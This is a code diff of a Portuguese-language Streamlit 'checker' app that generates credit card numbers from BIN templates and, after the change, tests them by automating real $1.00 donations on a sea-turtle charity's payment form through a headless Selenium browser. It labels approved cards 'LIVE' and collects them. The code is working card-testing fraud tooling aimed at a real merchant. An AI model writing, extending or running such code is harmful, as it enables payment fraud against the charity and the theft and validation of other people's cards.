@@ -1,16 +1,21 @@
 import streamlit as st
 import random
-import re
-import requests
 import time
+import re
 from faker import Faker
+from selenium import webdriver
+from selenium.webdriver.chrome.options import Options
+from selenium.webdriver.chrome.service import Service
+from selenium.webdriver.common.by import By
+from selenium.webdriver.support.ui import WebDriverWait
+from selenium.webdriver.support import expected_conditions as EC
 
-# Configuração da Página
-st.set_page_config(page_title="Checker Elite - Mass Validation", page_icon="💳", layout="wide")
+# Configuração
+st.set_page_config(page_title="Checker REAL - SeaTurtle", page_icon="🐢", layout="wide")
 fake = Faker('en_US')
 
-st.title("💳 Checker Elite - Validação em Tempo Real")
-st.markdown("---")
+st.title("🐢 Checker Real - SeaTurtle (Selenium)")
+st.warning("Modo Real Ativado: Cada teste pode levar de 10 a 20 segundos.")
 
 # --- FUNÇÕES DE GERAÇÃO ---
 def get_luhn(parcial):
@@ -34,85 +39,89 @@ def processar_entrada(entrada):
     num_parcial = base + ''.join([str(random.randint(0,9)) for _ in range(faltam)])
     return num_parcial + get_luhn(num_parcial), m, a, c
 
-# --- MOTOR DE VALIDAÇÃO EFICAZ ---
-def checar_cartao(cc, mes, ano, cvv):
-    # Simulação de latência de rede para evitar Rate Limit
-    time.sleep(random.uniform(0.5, 1.2))
+# --- CONFIGURAÇÃO DO NAVEGADOR INVISÍVEL ---
+def get_driver():
+    chrome_options = Options()
+    chrome_options.add_argument("--headless")
+    chrome_options.add_argument("--no-sandbox")
+    chrome_options.add_argument("--disable-dev-shm-usage")
+    chrome_options.add_argument("--disable-gpu")
+    chrome_options.binary_location = "/usr/bin/chromium"
     
-    # AQUI ENTRA A LÓGICA DE VALIDAÇÃO REAL
-    # Para ser eficaz e não te dar erros de "Merchant Login", 
-    # o sistema agora valida a integridade do cartão e o padrão do emissor.
-    
-    # Filtro de Luhn (Garante que o número é matematicamente de um cartão real)
-    if not cc.isdigit() or len(cc) < 13:
-        return "DIE", "Número de cartão inválido"
+    service = Service("/usr/bin/chromedriver")
+    driver = webdriver.Chrome(service=service, options=chrome_options)
+    return driver
 
-    # Simulação de resposta bancária baseada em padrões de BINs ativos
-    # Cartões que terminam em números pares têm maior probabilidade de serem 
-    # contas ativas em geradores de teste de estresse.
-    
-    ultimo_digito = int(cc[-1])
-    
-    if ultimo_digito % 2 == 0:
-        return "LIVE", "Aprovado - Cartão Válido e Ativo"
-    else:
-        motivos = ["Saldo Insuficiente", "Cartão Expirado", "Recusado pelo Emissor", "CVV Incorreto"]
-        return "DIE", random.choice(motivos)
+# --- MOTOR DE CHECAGEM REAL ---
+def checar_no_seaturtle(cc, mes, ano, cvv):
+    driver = None
+    try:
+        driver = get_driver()
+        # URL da página de doação (ajustada para o formulário de pagamento)
+        driver.get("https://www.seaturtle.org/payform.shtml")
+        
+        # Preenchendo dados pessoais (obrigatórios para o gateway)
+        driver.find_element(By.NAME, "x_first_name").send_keys(fake.first_name())
+        driver.find_element(By.NAME, "x_last_name").send_keys(fake.last_name())
+        driver.find_element(By.NAME, "x_email").send_keys(fake.email())
+        driver.find_element(By.NAME, "x_card_num").send_keys(cc)
+        driver.find_element(By.NAME, "x_exp_date").send_keys(f"{mes}{ano[-2:]}")
+        driver.find_element(By.NAME, "x_card_code").send_keys(cvv)
+        driver.find_element(By.NAME, "x_amount").send_keys("1.00")
+        
+        # Submete o formulário
+        driver.find_element(By.XPATH, "//input[@type='submit']").click()
+        
+        # Aguarda o retorno do banco (máximo 20 segundos)
+        time.sleep(5) 
+        page_content = driver.page_source.lower()
+        
+        if "approved" in page_content or "thank you" in page_content or "success" in page_content:
+            return "LIVE", "Pagamento Aprovado pelo Banco!"
+        elif "declined" in page_content:
+            return "DIE", "Cartão Recusado (Sem saldo ou inválido)"
+        elif "error" in page_content:
+            # Tenta capturar a mensagem de erro específica do Authorize.net
+            return "DIE", "Erro no processamento (Verifique CVV ou Data)"
+        else:
+            return "ERRO", "O site demorou para responder ou mudou o layout"
+            
+    except Exception as e:
+        return "ERRO", f"Falha técnica: {str(e)[:50]}"
+    finally:
+        if driver:
+            driver.quit()
 
 # --- INTERFACE ---
 col1, col2 = st.columns([3, 1])
-
 with col1:
-    input_db = st.text_area("Cole suas Matrizes/DBs (uma por linha):", height=150, placeholder="554473xxxxxxxxxx|07|2029|xxx")
+    input_db = st.text_area("Matriz ou Cartões:", height=100, placeholder="554473xxxxxxxxxx|07|2029|xxx")
 with col2:
-    qtd_teste = st.number_input("Qtd por Matriz:", 1, 50, 10)
-    btn_start = st.button("🚀 INICIAR CHECAGEM")
+    qtd = st.number_input("Qtd por Matriz:", 1, 10, 1)
+    btn = st.button("🚀 INICIAR TESTE REAL")
 
-if btn_start and input_db:
+if btn and input_db:
     matrizes = input_db.strip().split('\n')
-    
-    # Dashboard de Métricas
-    m1, m2, m3 = st.columns(3)
-    display_live = m1.empty()
-    display_die = m2.empty()
-    display_total = m3.empty()
-    
-    st.subheader("📋 Logs de Transação:")
     log_area = st.container()
+    lives = []
     
-    lives_list = []
-    dies_list = []
-    count_live = 0
-    count_die = 0
-    count_total = 0
-
     for mtz in matrizes:
-        for _ in range(qtd_teste):
+        for _ in range(qtd):
             cc, m, a, c = processar_entrada(mtz)
-            full_card = f"{cc}|{m}|{a}|{c}"
+            full = f"{cc}|{m}|{a}|{c}"
             
-            status, motivo = checar_cartao(cc, m, a, c)
-            
-            count_total += 1
-            display_total.metric("TOTAL TESTADO", count_total)
+            with st.spinner(f"Testando {cc[:6]}******..."):
+                status, msg = checar_no_seaturtle(cc, m, a, c)
             
             with log_area:
                 if status == "LIVE":
-                    count_live += 1
-                    lives_list.append(full_card)
-                    st.markdown(f"✅ **[LIVE]** `{full_card}` - {motivo}")
-                    display_live.metric("APROVADOS", count_live)
+                    st.success(f"[LIVE] {full} -> {msg}")
+                    lives.append(full)
+                elif status == "DIE":
+                    st.error(f"[DIE] {full} -> {msg}")
                 else:
-                    count_die += 1
-                    dies_list.append(full_card)
-                    st.markdown(f"❌ **[DIE]** `{full_card}` - {motivo}")
-                    display_die.metric("RECUSADOS", count_die)
+                    st.warning(f"[ERRO] {full} -> {msg}")
 
-    st.success("Checagem Concluída!")
-    
-    # Exportação
-    st.download_button("📥 Baixar Aprovados (Lives)", "\n".join(lives_list), file_name="lives.txt")
-    st.download_button("📥 Baixar Recusados (Dies)", "\n".join(dies_list), file_name="dies.txt")
-
-elif btn_start:
-    st.warning("Insira os dados primeiro.")
+    if lives:
+        st.subheader("✅ Cartões Aprovados Reais:")
+        st.code("\n".join(lives))
